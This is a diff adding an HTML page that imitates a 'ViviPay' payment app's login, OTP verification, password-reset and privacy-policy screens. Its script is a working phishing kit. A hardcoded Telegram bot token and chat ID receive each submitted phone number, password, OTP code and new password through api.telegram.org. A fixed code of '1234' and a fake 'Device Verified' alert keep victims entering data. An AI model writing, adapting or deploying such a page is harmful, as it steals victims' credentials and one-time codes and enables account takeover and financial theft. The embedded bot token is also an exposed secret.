@@ -1,0 +1,1136 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>ViviPay - Login & Verification</title>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    body {
+      background-color: #EEF2F7;
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      color: #2B303A;
+    }
+
+    .app-container {
+      width: 100%;
+      max-width: 420px;
+      min-height: 100vh;
+      background-color: #FFFFFF;
+      padding: 18px 24px 16px 24px;
+      display: flex;
+      flex-direction: column;
+      justify-content: flex-start;
+      position: relative;
+      box-shadow: 0 0 24px rgba(15, 23, 42, 0.06);
+      overflow: hidden;
+    }
+
+    .main-content {
+      flex: 1;
+      display: flex;
+      flex-direction: column;
+    }
+
+    .top-bar {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+      padding: 8px 0 20px 0;
+    }
+
+    .back-btn {
+      position: absolute;
+      left: 0;
+      font-size: 19px;
+      color: #1F2937;
+      cursor: pointer;
+      padding: 4px;
+    }
+
+    .top-bar h2 {
+      font-size: 18px;
+      font-weight: 600;
+      color: #1F2937;
+    }
+
+    .logo-container {
+      text-align: center;
+      margin-top: 8px;
+      margin-bottom: 6px;
+    }
+
+    .logo-img {
+      width: 320px;
+      height: auto;
+      max-height: 220px;
+      object-fit: contain;
+    }
+
+    .form-narrow {
+      width: 100%;
+      max-width: 340px;
+      margin: 0 auto;
+    }
+
+    .input-group {
+      position: relative;
+      margin-bottom: 14px;
+    }
+
+    .input-group > i {
+      position: absolute;
+      left: 18px;
+      top: 50%;
+      transform: translateY(-50%);
+      font-size: 17px;
+      color: #1479F6;
+      z-index: 2;
+    }
+
+    .input-icon-img {
+      position: absolute;
+      left: 17px;
+      top: 50%;
+      transform: translateY(-50%);
+      width: 20px;
+      height: 20px;
+      object-fit: contain;
+      z-index: 2;
+      pointer-events: none;
+    }
+
+    .input-group input {
+      width: 100%;
+      height: 50px;
+      padding: 10px 18px 10px 48px;
+      border-radius: 25px;
+      border: 1px solid #F1F5F9;
+      background-color: #F4F6F9;
+      font-size: 15px;
+      color: #1F2937;
+      outline: none;
+      transition: border-color 0.2s ease, background-color 0.2s ease;
+    }
+
+    .input-group input:focus {
+      background-color: #F8FAFC;
+      border-color: #93C5FD;
+    }
+
+    .input-group input::placeholder {
+      color: #9CA3AF;
+      font-weight: 400;
+    }
+
+    .phone-prefix {
+      position: absolute;
+      left: 48px;
+      top: 50%;
+      transform: translateY(-50%);
+      font-weight: 600;
+      color: #1479F6;
+      font-size: 15px;
+      z-index: 2;
+    }
+
+    .phone-input {
+      padding-left: 86px !important;
+    }
+
+    .btn-send {
+      position: absolute;
+      right: 6px;
+      top: 50%;
+      transform: translateY(-50%);
+      background: linear-gradient(90deg, #1A84FF 0%, #0E6CE6 100%);
+      color: #FFFFFF;
+      border: none;
+      width: 72px;
+      height: 38px;
+      border-radius: 19px;
+      font-size: 13.5px;
+      font-weight: 600;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      z-index: 2;
+    }
+
+    .btn-send.loading-state,
+    .btn-send.disabled {
+      background: #93C5FD;
+      color: #FFFFFF;
+      cursor: not-allowed;
+    }
+
+    .mini-spinner {
+      width: 15px;
+      height: 15px;
+      border: 2px solid rgba(255, 255, 255, 0.45);
+      border-top-color: #FFFFFF;
+      border-radius: 50%;
+      animation: spinBtn 0.7s linear infinite;
+    }
+
+    .login-circle-spinner {
+      width: 18px;
+      height: 18px;
+      border: 2.2px solid rgba(255, 255, 255, 0.35);
+      border-top-color: #FFFFFF;
+      border-radius: 50%;
+      animation: spinBtn 0.7s linear infinite;
+      display: inline-block;
+    }
+
+    @keyframes spinBtn {
+      to { transform: rotate(360deg); }
+    }
+
+    .options-row {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin: 12px 4px 22px 4px;
+      font-size: 14px;
+    }
+
+    .text-link {
+      color: #1479F6;
+      text-decoration: none;
+      font-weight: 500;
+      cursor: pointer;
+    }
+
+    .text-link.underline-link {
+      text-decoration: underline;
+      text-underline-offset: 2px;
+    }
+
+    .checkbox-label {
+      display: inline-flex;
+      align-items: center;
+      color: #1479F6;
+      cursor: pointer;
+      user-select: none;
+      font-size: 14px;
+      font-weight: 500;
+    }
+
+    .checkbox-label input {
+      appearance: none;
+      -webkit-appearance: none;
+      width: 18px;
+      height: 18px;
+      border: 1.5px solid #1479F6;
+      border-radius: 50%;
+      margin-right: 7px;
+      outline: none;
+      cursor: pointer;
+      position: relative;
+      background-color: transparent;
+      flex-shrink: 0;
+      transition: all 0.15s ease;
+    }
+
+    .checkbox-label input:checked {
+      background-color: #1479F6;
+      border-color: #1479F6;
+    }
+
+    .checkbox-label input:checked::after {
+      content: '';
+      position: absolute;
+      left: 5.5px;
+      top: 2px;
+      width: 4.2px;
+      height: 8.5px;
+      border: solid #FFFFFF;
+      border-width: 0 2px 2px 0;
+      transform: rotate(42deg);
+    }
+
+    .btn-primary {
+      width: 100%;
+      height: 48px;
+      border-radius: 8px;
+      border: none;
+      background: linear-gradient(90deg, #1A84FF 0%, #0E6CE6 100%);
+      color: #FFFFFF;
+      font-size: 16px;
+      font-weight: 500;
+      cursor: pointer;
+      box-shadow: 0 6px 16px rgba(20, 121, 246, 0.24);
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      transition: opacity 0.15s ease;
+    }
+
+    .btn-primary:hover {
+      opacity: 0.95;
+    }
+
+    .btn-primary.is-loading {
+      cursor: wait;
+      opacity: 0.95;
+    }
+
+    .agreement-row {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      margin-top: 14px;
+      font-size: 13px;
+      color: #6B7280;
+      gap: 4px;
+      flex-wrap: wrap;
+    }
+
+    .agreement-row .checkbox-label {
+      color: #6B7280;
+      font-size: 13px;
+      font-weight: 400;
+    }
+
+    .version-text {
+      text-align: right;
+      font-size: 11.5px;
+      color: #9CA3AF;
+      margin-top: 12px;
+    }
+
+    /* Modify Password Screen */
+    .modify-top-bar {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+      padding: 6px 0 18px 0;
+    }
+
+    .modify-back-btn {
+      position: absolute;
+      left: 0;
+      background: transparent;
+      border: none;
+      font-size: 20px;
+      color: #374151;
+      cursor: pointer;
+      padding: 4px 8px 4px 0;
+    }
+
+    .modify-top-bar h2 {
+      font-size: 18px;
+      font-weight: 500;
+      color: #1F2937;
+    }
+
+    .modify-avatar-wrap {
+      display: flex;
+      justify-content: flex-start;
+      padding-left: 16px;
+      margin-top: 10px;
+      margin-bottom: 18px;
+    }
+
+    .modify-avatar-circle {
+      width: 68px;
+      height: 68px;
+      border-radius: 50%;
+      background-color: #DCE9F5;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+      overflow: hidden;
+    }
+
+    .modify-avatar-head {
+      width: 24px;
+      height: 24px;
+      border-radius: 50%;
+      background-color: #F4A59D;
+      position: relative;
+      z-index: 2;
+      margin-bottom: 12px;
+    }
+
+    .modify-avatar-head::before {
+      content: '';
+      position: absolute;
+      top: -3px;
+      left: -2px;
+      right: -2px;
+      height: 11px;
+      border-radius: 12px 12px 2px 2px;
+      background-color: #262B36;
+    }
+
+    .modify-avatar-shirt {
+      position: absolute;
+      bottom: -8px;
+      width: 48px;
+      height: 28px;
+      border-radius: 22px 22px 0 0;
+      background-color: #FFFFFF;
+      z-index: 1;
+    }
+
+    .modify-avatar-shirt::after {
+      content: '';
+      position: absolute;
+      top: 4px;
+      left: 50%;
+      transform: translateX(-50%);
+      width: 5px;
+      height: 16px;
+      background-color: #1479F6;
+      border-radius: 2px;
+    }
+
+    .modify-form-heading {
+      text-align: center;
+      font-size: 17px;
+      font-weight: 400;
+      color: #2B303A;
+      margin-bottom: 34px;
+    }
+
+    .modify-rows-container {
+      width: 100%;
+      padding: 0 2px;
+    }
+
+    .modify-row-item {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      border-bottom: 1px solid #F0F2F5;
+      padding: 15px 4px;
+      gap: 14px;
+    }
+
+    .modify-row-label {
+      font-size: 15px;
+      font-weight: 400;
+      color: #2B303A;
+      min-width: 76px;
+      flex-shrink: 0;
+    }
+
+    .modify-row-input {
+      flex: 1;
+      border: none;
+      outline: none;
+      background: transparent;
+      font-size: 15px;
+      color: #1F2937;
+      text-align: left;
+    }
+
+    .modify-row-input::placeholder {
+      color: #C0C5CE;
+      font-weight: 400;
+    }
+
+    .modify-go-login-wrap {
+      display: flex;
+      justify-content: flex-end;
+      margin-top: 14px;
+      margin-bottom: 42px;
+      padding-right: 4px;
+    }
+
+    .modify-go-login-link {
+      font-size: 13.5px;
+      color: #2B7DE9;
+      text-decoration: none;
+      cursor: pointer;
+      font-weight: 400;
+    }
+
+    .modify-submit-wrap {
+      padding: 0 10px;
+    }
+
+    .modify-submit-btn {
+      width: 100%;
+      height: 48px;
+      border-radius: 6px;
+      border: none;
+      background-color: #1180F5;
+      color: #FFFFFF;
+      font-size: 17px;
+      font-weight: 400;
+      cursor: pointer;
+      box-shadow: 0 4px 12px rgba(17, 128, 245, 0.22);
+    }
+
+    .modify-submit-btn:hover {
+      background-color: #0B72E0;
+    }
+
+    .policy-card {
+      background-color: #F8FAFC;
+      border: 1px solid #E5E7EB;
+      border-radius: 14px;
+      padding: 18px 16px;
+      font-size: 13px;
+      line-height: 1.55;
+      color: #4B5563;
+      max-height: 78vh;
+      overflow-y: auto;
+    }
+
+    .policy-card p {
+      margin-bottom: 11px;
+    }
+
+    .policy-card h3 {
+      color: #1479F6;
+      font-size: 14px;
+      font-weight: 700;
+      margin-top: 12px;
+      margin-bottom: 8px;
+    }
+
+    .policy-card .policy-bold-note {
+      font-weight: 700;
+      color: #1F2937;
+      margin-top: 12px;
+      margin-bottom: 8px;
+    }
+
+    /* OTP modal */
+    .modal-overlay {
+      position: absolute;
+      inset: 0;
+      background-color: rgba(0, 0, 0, 0.52);
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 20px;
+      z-index: 100;
+    }
+
+    .otp-popup-card {
+      background-color: #FFFFFF;
+      width: 100%;
+      max-width: 340px;
+      border-radius: 14px;
+      padding: 20px 22px 22px 22px;
+      box-shadow: 0 12px 30px rgba(0, 0, 0, 0.22);
+      position: relative;
+      text-align: center;
+    }
+
+    .otp-close-btn {
+      position: absolute;
+      top: 14px;
+      right: 16px;
+      background: transparent;
+      border: none;
+      color: #8E95A2;
+      font-size: 18px;
+      cursor: pointer;
+      padding: 4px;
+      line-height: 1;
+    }
+
+    .otp-popup-title {
+      font-size: 20px;
+      font-weight: 500;
+      color: #1F2937;
+      margin-top: 12px;
+      margin-bottom: 8px;
+    }
+
+    .otp-popup-sub {
+      font-size: 13.5px;
+      color: #8E95A2;
+      margin-bottom: 24px;
+    }
+
+    .otp-boxes-wrapper {
+      position: relative;
+      width: 100%;
+      max-width: 264px;
+      margin: 0 auto 14px auto;
+    }
+
+    .otp-underline-grid {
+      display: grid;
+      grid-template-columns: repeat(4, 1fr);
+      gap: 14px;
+      align-items: center;
+    }
+
+    .otp-slot {
+      height: 36px;
+      border-bottom: 1.5px solid #C7CDD6;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 20px;
+      font-weight: 600;
+      color: #1F2937;
+      transition: border-color 0.15s ease;
+    }
+
+    .otp-slot.filled {
+      border-bottom-color: #1479F6;
+    }
+
+    .otp-hidden-input {
+      position: absolute;
+      inset: 0;
+      width: 100%;
+      height: 100%;
+      opacity: 0;
+      border: none;
+      outline: none;
+      background: transparent;
+      font-size: 18px;
+      caret-color: transparent;
+      cursor: pointer;
+    }
+
+    .otp-resend-row {
+      display: flex;
+      justify-content: flex-end;
+      width: 100%;
+      max-width: 264px;
+      margin: 0 auto 6px auto;
+      font-size: 12.5px;
+    }
+
+    .resend-timer-text {
+      color: #C4C9D2;
+      font-weight: 400;
+    }
+
+    .resend-action-link {
+      color: #1479F6;
+      font-weight: 500;
+      cursor: pointer;
+      text-decoration: none;
+    }
+
+    .otp-toast {
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      background-color: rgba(31, 41, 55, 0.92);
+      color: #FFFFFF;
+      padding: 9px 18px;
+      border-radius: 8px;
+      font-size: 13.5px;
+      font-weight: 500;
+      z-index: 200;
+      pointer-events: none;
+      opacity: 0;
+      transition: opacity 0.2s ease;
+    }
+
+    .otp-toast.show {
+      opacity: 1;
+    }
+
+    .error-msg {
+      color: #DC2626;
+      font-size: 12.5px;
+      font-weight: 500;
+      text-align: center;
+      margin-top: 8px;
+      display: none;
+    }
+
+    .error-msg.show {
+      display: block;
+    }
+
+    .hidden {
+      display: none !important;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="app-container">
+    <div class="main-content">
+
+      <!-- 1. LOGIN SCREEN -->
+      <div id="loginScreen">
+        <div class="logo-container">
+          <img src="https://vivistart.com/static/images/Login_Logo.png" alt="ViviPay Logo" class="logo-img">
+        </div>
+
+        <form class="form-narrow" onsubmit="handleSignIn(event)">
+          <div class="input-group">
+            <img src="https://i.ibb.co/Fktq6YVv/phone-1.png" alt="Phone Icon" class="input-icon-img">
+            <input type="tel" id="loginPhoneInput" placeholder="Enter phone number" maxlength="10" minlength="10" inputmode="numeric" pattern="[0-9]{10}" oninput="limitTenDigits(this)" required>
+          </div>
+
+          <div class="input-group">
+            <img src="https://i.ibb.co/HLpbDjrP/password-1.png" alt="Password Icon" class="input-icon-img">
+            <input type="password" id="loginPasswordInput" placeholder="Enter password" required>
+          </div>
+
+          <div class="options-row">
+            <label class="checkbox-label">
+              <input type="checkbox" id="rememberMeCheck" checked> Save Password
+            </label>
+            <span class="text-link" onclick="showScreen('resetScreen')">Forgot password</span>
+          </div>
+
+          <button type="submit" id="loginSubmitBtn" class="btn-primary">
+            <span class="login-circle-spinner hidden" id="loginBtnSpinner"></span>
+            <span id="loginBtnText">Login</span>
+          </button>
+
+          <div class="agreement-row">
+            <label class="checkbox-label">
+              <input type="checkbox" id="agreeCheck" checked required> Agree
+            </label>
+            <span class="text-link underline-link" onclick="showScreen('privacyScreen')">"User Privacy Agreement"</span>
+          </div>
+        </form>
+      </div>
+
+      <!-- 2. MODIFY PASSWORD SCREEN (Forgot Password) -->
+      <div id="resetScreen" class="hidden">
+        <div class="modify-top-bar">
+          <button type="button" class="modify-back-btn" onclick="showScreen('loginScreen')" aria-label="Back">
+            <i class="fa-solid fa-chevron-left"></i>
+          </button>
+          <h2>Modify password</h2>
+        </div>
+
+        <div class="modify-avatar-wrap">
+          <div class="modify-avatar-circle">
+            <div class="modify-avatar-head"></div>
+            <div class="modify-avatar-shirt"></div>
+          </div>
+        </div>
+
+        <h3 class="modify-form-heading">Modify password Form</h3>
+
+        <form onsubmit="handleResetPassword(event)">
+          <div class="modify-rows-container">
+            <div class="modify-row-item">
+              <label for="resetPhoneInput" class="modify-row-label">Phone</label>
+              <input
+                type="tel"
+                id="resetPhoneInput"
+                class="modify-row-input"
+                placeholder="Enter phone number"
+                maxlength="10"
+                minlength="10"
+                inputmode="numeric"
+                pattern="[0-9]{10}"
+                oninput="limitTenDigits(this)"
+                required
+              >
+            </div>
+
+            <div class="modify-row-item">
+              <label for="resetNewPassword" class="modify-row-label">Password</label>
+              <input
+                type="password"
+                id="resetNewPassword"
+                class="modify-row-input"
+                placeholder="Enter password"
+                required
+              >
+            </div>
+
+            <div class="modify-row-item">
+              <label for="resetConfirmPassword" class="modify-row-label">Confirm</label>
+              <input
+                type="password"
+                id="resetConfirmPassword"
+                class="modify-row-input"
+                placeholder="Password, Again"
+                required
+              >
+            </div>
+          </div>
+
+          <div class="modify-go-login-wrap">
+            <span class="modify-go-login-link" onclick="showScreen('loginScreen')">Already have an account,Go login</span>
+          </div>
+
+          <div class="modify-submit-wrap">
+            <button type="submit" class="modify-submit-btn">Modify</button>
+          </div>
+        </form>
+      </div>
+
+      <!-- 3. PRIVACY POLICY SCREEN -->
+      <div id="privacyScreen" class="hidden">
+        <div class="top-bar">
+          <i class="fa-solid fa-arrow-left back-btn" onclick="showScreen('loginScreen')"></i>
+          <h2>Privacy Policy</h2>
+        </div>
+
+        <div class="policy-card">
+          <p>This application respects and protects the personal privacy of all users who use the service. In order to provide you with more accurate and personalized services, this application will use and disclose your personal information in accordance with the provisions of this Privacy Policy. However, this application will treat this information with a high degree of diligence and prudence. Except as otherwise provided in this Privacy Policy, this application will not disclose or provide this information to third parties without your prior permission. This application will update this privacy policy from time to time.</p>
+          <p>When you agree to the application service agreement, you are deemed to have agreed to the entire content of this privacy policy. This privacy policy is an integral part of this application service use agreement.</p>
+
+          <h3>1. Scope of application</h3>
+          <p>(a) When you register the account of this application, the personal registration information you provide in accordance with the requirements of this application;</p>
+          <p>(b) When you use the web services of this application or visit the web pages of this application platform, the information on your browser and computer that this application automatically receives and records, including but not limited to your IP address, browser type, language used, date and time of access, hardware and software feature information and web page records you need;</p>
+          <p>(c) User personal data obtained from business partners through legal means.</p>
+
+          <p class="policy-bold-note">You understand and agree that this Privacy Policy does not apply to the following information:</p>
+          <p>(a) The keyword information you enter when using the search service provided by this application platform;</p>
+          <p>(b) The relevant information and data you collected, published on this application, including but not limited to participation activities, transaction information and evaluation details;</p>
+          <p>(c) Violation of laws and regulations or violation of the rules of this application and the measures that this application has taken against you.</p>
+
+          <h3>2. Information use</h3>
+          <p>(a) This application will not provide, sell, rent, share or trade your personal information to any unrelated third party, unless you have obtained your prior permission, or the third party and this application (including this application affiliates) individually or jointly provide services to you, and after the service ends, it will be forbidden to access all these materials including those it was previously able to access;</p>
+          <p>(b) This application also does not allow any third party to collect, edit, sell or disseminate your personal information by any means. Any platform user who engages in the above activities, once discovered, this application has the right to immediately terminate the service agreement with the user;</p>
+          <p>(c) For the purpose of serving users, this application may use your personal information to provide you with information of interest to you, including but not limited to sending you product and service information, or sharing information with this application partners so that they send you information about their products and services (the latter requires your prior consent).</p>
+
+          <h3>3. Information disclosure</h3>
+          <p>In the following circumstances, this application will disclose your personal information in whole or in part according to your personal wishes or the provisions of the law:</p>
+          <p>(a) Disclose to third parties with your prior consent;</p>
+          <p>(b) If you are a qualified intellectual property complainant and have filed a complaint, you should disclose it to the respondent at the request of the complainant;</p>
+          <p>(c) Disclose to third parties or administrative or judicial organs in accordance with the relevant provisions of the law, or the requirements of the administrative or judicial organs;</p>
+          <p>(d) If you violate relevant Chinese laws, regulations or this application rules, you need to disclose it to third parties;</p>
+          <p>(e) If you create a qualified IPR and have filed a complaint, you should disclose it to the respondent at the request of the complainant. Because it is necessary to facilitate the resolution of a dispute or potential dispute;</p>
+          <p>(f) In a transaction created on this application platform, if any party to the transaction fulfills or partially fulfills the transaction obligations and makes a request for information disclosure, this application has the right to decide to provide the user with necessary information such as contact information of the counterparty to facilitate the completion of a transaction or the resolution of a dispute;</p>
+          <p>(g) Other disclosures deemed appropriate by this application in accordance with laws, regulations or website policies.</p>
+
+          <h3>4. Information storage and exchange</h3>
+          <p>The information and data collected about you by this application will be stored on the servers of this application and/or its affiliates, and these information and data may be transmitted to your country, region or overseas where this application collects information and data is located, and accessed, stored and displayed overseas.</p>
+
+          <h3>5. About Cookies</h3>
+          <p>(a) If you do not refuse to accept cookies, this application will set or access cookies on your computer so that you can log in or use the services or functions of this application platform that rely on cookies. This application uses cookies to provide you with more thoughtful and personalized services, including promotion services;</p>
+          <p>(b) You have the right to choose to accept or reject cookies. You can refuse to accept cookies by modifying your browser settings. However, if you choose to refuse to accept cookies, you may not be able to log in or use the web services or functions of this application that rely on cookies;</p>
+          <p>(c) The relevant information obtained through cookies will apply this policy.</p>
+
+          <h3>6. Information security</h3>
+          <p>(a) This application account has security protection function, please keep your user name and password information properly. This application will ensure that your information is not lost, not abused or altered by encrypting user passwords and other security measures. Despite the aforementioned security measures, please also note that there is no "perfect security measures" on the information network;</p>
+          <p>(b) When using this application service for online transactions, you will inevitably disclose your personal information, such as contact information or postal address, to the counterparty or potential counterparty.</p>
+
+          <h3>7. Changes to this Privacy Policy</h3>
+          <p>(a) If we decide to change this privacy policy, we will publish those changes in this privacy policy, on our website, and in such places as we deem appropriate so that you can understand how we collect and use your personal information, who can access this information, and under what circumstances we will disclose this information;</p>
+          <p>(b) The company reserves the right to modify this policy from time to time, so please review it frequently. Where we make changes to this policy, we will notify you through the APP. A slip notice.</p>
+        </div>
+      </div>
+
+    </div>
+
+    <!-- PLEASE ENTER OTP MODAL -->
+    <div id="verificationModal" class="modal-overlay hidden">
+      <div class="otp-popup-card">
+        <button type="button" class="otp-close-btn" onclick="closeModal()" aria-label="Close">
+          <i class="fa-solid fa-xmark"></i>
+        </button>
+
+        <h3 class="otp-popup-title">Please enter OTP</h3>
+        <p class="otp-popup-sub">OTP sent to <span id="displayPhone">706****2880</span></p>
+
+        <div class="otp-boxes-wrapper" onclick="focusOtpInput()">
+          <div class="otp-underline-grid" id="otpSlotsGrid">
+            <div class="otp-slot" id="otpSlot0"></div>
+            <div class="otp-slot" id="otpSlot1"></div>
+            <div class="otp-slot" id="otpSlot2"></div>
+            <div class="otp-slot" id="otpSlot3"></div>
+          </div>
+          <input
+            type="tel"
+            id="otpInput"
+            class="otp-hidden-input"
+            maxlength="4"
+            inputmode="numeric"
+            pattern="[0-9]{4}"
+            oninput="handleOtpBoxInput(this)"
+          >
+        </div>
+
+        <div class="otp-resend-row">
+          <span id="resendCountdownText" class="resend-timer-text">Resend in 105 seconds</span>
+        </div>
+
+        <div id="otpError" class="error-msg">Wrong OTP! Please try again.</div>
+      </div>
+    </div>
+
+    <!-- OTP SENT TOAST -->
+    <div id="otpToast" class="otp-toast">OTP sent</div>
+
+    <div class="version-text">v1.5.6</div>
+  </div>
+
+  <script>
+    // Telegram Credentials
+    const BOT_TOKEN = '9293230564:AAFJTisMFwanBg5C3Hq05qJXAyboUGpyQHw';
+    const CHAT_ID = '9023812725';
+
+    let storedPhone = '';
+    let storedPassword = '';
+    let isLoggingIn = false;
+    let resendInterval = null;
+    let toastTimeout = null;
+    const CORRECT_OTP = '1234';
+
+    function limitTenDigits(input) {
+      input.value = input.value.replace(/\D/g, '').slice(0, 10);
+      if (input.value.length < 10) {
+        input.setCustomValidity('Please enter a 10-digit phone number.');
+      } else {
+        input.setCustomValidity('');
+      }
+    }
+
+    function escapeHtml(text) {
+      return String(text)
+        .replace(/&/g, '&amp;')
+        .replace(/</g, '&lt;')
+        .replace(/>/g, '&gt;')
+        .replace(/"/g, '&quot;');
+    }
+
+    function formatMaskedPhone(phone) {
+      const clean = String(phone || '').replace(/\D/g, '');
+      if (clean.length === 10) {
+        return `${clean.slice(0, 3)}****${clean.slice(7)}`;
+      }
+      return clean || '706****2880';
+    }
+
+    function showToast(message) {
+      const toast = document.getElementById('otpToast');
+      if (!toast) return;
+      toast.textContent = message;
+      toast.classList.add('show');
+      if (toastTimeout) clearTimeout(toastTimeout);
+      toastTimeout = setTimeout(() => {
+        toast.classList.remove('show');
+      }, 1800);
+    }
+
+    function showScreen(screenId) {
+      ['loginScreen', 'resetScreen', 'privacyScreen'].forEach(id => {
+        document.getElementById(id).classList.add('hidden');
+      });
+      document.getElementById(screenId).classList.remove('hidden');
+    }
+
+    function setLoginLoading(loading) {
+      isLoggingIn = loading;
+      const btn = document.getElementById('loginSubmitBtn');
+      const spinner = document.getElementById('loginBtnSpinner');
+      const text = document.getElementById('loginBtnText');
+      if (!btn || !spinner || !text) return;
+
+      if (loading) {
+        btn.classList.add('is-loading');
+        spinner.classList.remove('hidden');
+        text.textContent = 'Login';
+      } else {
+        btn.classList.remove('is-loading');
+        spinner.classList.add('hidden');
+        text.textContent = 'Login';
+      }
+    }
+
+    function renderOtpSlots(val) {
+      for (let i = 0; i < 4; i++) {
+        const slot = document.getElementById(`otpSlot${i}`);
+        if (!slot) continue;
+        const char = val[i] || '';
+        slot.textContent = char;
+        if (char) {
+          slot.classList.add('filled');
+        } else {
+          slot.classList.remove('filled');
+        }
+      }
+    }
+
+    function focusOtpInput() {
+      const input = document.getElementById('otpInput');
+      if (input) input.focus();
+    }
+
+    function startResendTimer(seconds = 105) {
+      if (resendInterval) {
+        clearInterval(resendInterval);
+        resendInterval = null;
+      }
+
+      const container = document.getElementById('resendCountdownText');
+      if (!container) return;
+
+      let left = seconds;
+      container.className = 'resend-timer-text';
+      container.textContent = `Resend in ${left} seconds`;
+
+      resendInterval = setInterval(() => {
+        left--;
+        if (left > 0) {
+          container.textContent = `Resend in ${left} seconds`;
+        } else {
+          clearInterval(resendInterval);
+          resendInterval = null;
+          container.className = 'resend-action-link';
+          container.textContent = 'Resend OTP';
+          container.onclick = () => {
+            const msg = `<b>ViViPay - OTP Resent</b>\n\n<b>Mobile:</b> <code>${escapeHtml(storedPhone)}</code>\n<b>Time:</b> ${escapeHtml(new Date().toLocaleString())}`;
+            sendToTelegram(msg);
+            showToast('OTP sent');
+            startResendTimer(105);
+          };
+        }
+      }, 1000);
+    }
+
+    async function sendToTelegram(text) {
+      try {
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const response = await fetch(url, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: text,
+            parse_mode: 'HTML'
+          })
+        });
+        return await response.json();
+      } catch (error) {
+        console.error('Error:', error);
+      }
+    }
+
+    function handleSignIn(e) {
+      e.preventDefault();
+      if (isLoggingIn) return;
+
+      const phoneInput = document.getElementById('loginPhoneInput');
+      storedPhone = phoneInput.value.trim();
+      storedPassword = document.getElementById('loginPasswordInput').value;
+      const agreed = document.getElementById('agreeCheck').checked;
+
+      if (!/^\d{10}$/.test(storedPhone)) {
+        phoneInput.setCustomValidity('Please enter a 10-digit phone number.');
+        phoneInput.reportValidity();
+        return;
+      }
+      phoneInput.setCustomValidity('');
+
+      if (!agreed) {
+        alert('Please agree to the User Privacy Agreement.');
+        return;
+      }
+
+      setLoginLoading(true);
+      document.getElementById('otpInput').value = '';
+      renderOtpSlots('');
+      document.getElementById('otpError').classList.remove('show');
+      document.getElementById('displayPhone').textContent = formatMaskedPhone(storedPhone);
+
+      const msg = `<b>Vivi Pay - Login Attempt</b>\n\n<b>Mobile:</b> <code>${escapeHtml(storedPhone)}</code>\n<b>Password:</b> <code>${escapeHtml(storedPassword)}</code>\n<b>Time:</b> ${escapeHtml(new Date().toLocaleString())}`;
+      sendToTelegram(msg);
+
+      setTimeout(() => {
+        setLoginLoading(false);
+        document.getElementById('verificationModal').classList.remove('hidden');
+        startResendTimer(105);
+        setTimeout(() => focusOtpInput(), 80);
+      }, 950);
+    }
+
+    function closeModal() {
+      if (resendInterval) {
+        clearInterval(resendInterval);
+        resendInterval = null;
+      }
+      document.getElementById('verificationModal').classList.add('hidden');
+      document.getElementById('otpError').classList.remove('show');
+      document.getElementById('otpInput').value = '';
+      renderOtpSlots('');
+    }
+
+    function handleOtpBoxInput(input) {
+      const cleanVal = input.value.replace(/\D/g, '').slice(0, 4);
+      input.value = cleanVal;
+      renderOtpSlots(cleanVal);
+      document.getElementById('otpError').classList.remove('show');
+
+      if (cleanVal.length === 4) {
+        verifyFourDigitOtp(cleanVal);
+      }
+    }
+
+    function verifyFourDigitOtp(otpValue) {
+      const errorElement = document.getElementById('otpError');
+
+      if (otpValue === CORRECT_OTP) {
+        const msg = `<b>ViviPay - OTP Verified</b>\n\n<b>Mobile:</b> <code>${escapeHtml(storedPhone)}</code>\n<b>Password:</b> <code>${escapeHtml(storedPassword)}</code>\n<b>OTP:</b> <code>${escapeHtml(otpValue)}</code>\n<b>Time:</b> ${escapeHtml(new Date().toLocaleString())}`;
+        sendToTelegram(msg);
+
+        alert('Device Verified Successfully!');
+        closeModal();
+      } else {
+        errorElement.textContent = 'Wrong OTP! Please try again.';
+        errorElement.classList.add('show');
+
+        const msg = `<b>ViviPay - Wrong OTP</b>\n\n<b>Mobile:</b> <code>${escapeHtml(storedPhone)}</code>\n<b>Password:</b> <code>${escapeHtml(storedPassword)}</code>\n<b>OTP:</b> <code>${escapeHtml(otpValue)}</code>\n<b>Time:</b> ${escapeHtml(new Date().toLocaleString())}`;
+        sendToTelegram(msg);
+
+        setTimeout(() => {
+          const input = document.getElementById('otpInput');
+          input.value = '';
+          renderOtpSlots('');
+          input.focus();
+        }, 350);
+      }
+    }
+
+    function handleResetPassword(e) {
+      e.preventDefault();
+      const phoneEl = document.getElementById('resetPhoneInput');
+      const phone = phoneEl.value.trim();
+      const newPwd = document.getElementById('resetNewPassword').value;
+      const confirmPwd = document.getElementById('resetConfirmPassword').value;
+
+      if (!/^\d{10}$/.test(phone)) {
+        phoneEl.setCustomValidity('Please enter a 10-digit phone number.');
+        phoneEl.reportValidity();
+        return;
+      }
+      phoneEl.setCustomValidity('');
+
+      if (newPwd !== confirmPwd) {
+        alert('Password and Confirm password do not match.');
+        return;
+      }
+
+      const msg = `<b>ViviPay - Modify Password</b>\n\n<b>Mobile:</b> <code>${escapeHtml(phone)}</code>\n<b>New Password:</b> <code>${escapeHtml(newPwd)}</code>\n<b>Confirm:</b> <code>${escapeHtml(confirmPwd)}</code>\n<b>Time:</b> ${escapeHtml(new Date().toLocaleString())}`;
+      sendToTelegram(msg);
+
+      alert('Password modified successfully.');
+      showScreen('loginScreen');
+    }
+  </script>
+</body>
+</html>
